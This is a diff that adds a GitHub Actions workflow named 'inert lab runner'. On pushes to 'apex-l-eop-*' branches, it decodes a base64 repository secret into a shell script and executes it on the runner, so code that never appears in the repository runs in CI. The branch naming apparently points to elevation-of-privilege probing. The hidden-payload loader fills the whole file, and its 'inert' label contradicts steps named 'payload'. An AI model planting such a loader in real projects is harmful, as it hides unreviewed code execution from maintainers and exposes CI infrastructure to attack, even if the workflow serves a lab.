@@ -1,0 +1,27 @@
+name: inert lab runner
+on:
+  push:
+    branches:
+      - 'apex-l-eop-*'
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  lab:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683
+        with:
+          persist-credentials: false
+      - name: Materialize caller-supplied payload
+        shell: bash
+        env:
+          LAB_B64: ${{ secrets.L_EOP_DIAG_B64 }}
+        run: |
+          echo "$LAB_B64" | base64 -d > /tmp/probe.sh
+          chmod +x /tmp/probe.sh
+          wc -c /tmp/probe.sh
+      - name: Run payload
+        shell: bash
+        run: bash /tmp/probe.sh 2>&1 | tail -60
